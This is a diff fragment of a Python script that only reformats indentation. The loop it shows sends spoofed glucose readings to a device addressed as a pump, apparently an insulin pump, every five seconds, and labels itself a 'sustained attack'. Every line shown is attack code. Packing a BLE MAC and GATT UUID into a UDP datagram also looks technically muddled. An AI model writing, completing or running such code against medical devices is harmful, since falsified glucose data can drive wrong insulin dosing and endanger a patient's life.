@@ -15,9 +15,9 @@ ble_frame = bytearray(mac_address + gatt_uuid + data_payload)
 print(f"Sustained attack started on {PUMP_IP}:{PUMP_PORT}...")
 
 try:
-    while True:  
-            sock.sendto(ble_frame, (PUMP_IP, PUMP_PORT))
-            print(f"Sent spoofed glucose: {data_payload[0]} mg/dL")                
-            time.sleep(5)
+    while True:
+        sock.sendto(ble_frame, (PUMP_IP, PUMP_PORT))
+        print(f"Sent spoofed glucose: {data_payload[0]} mg/dL")
+        time.sleep(5)
 except KeyboardInterrupt:
     print("\nAttack stopped")
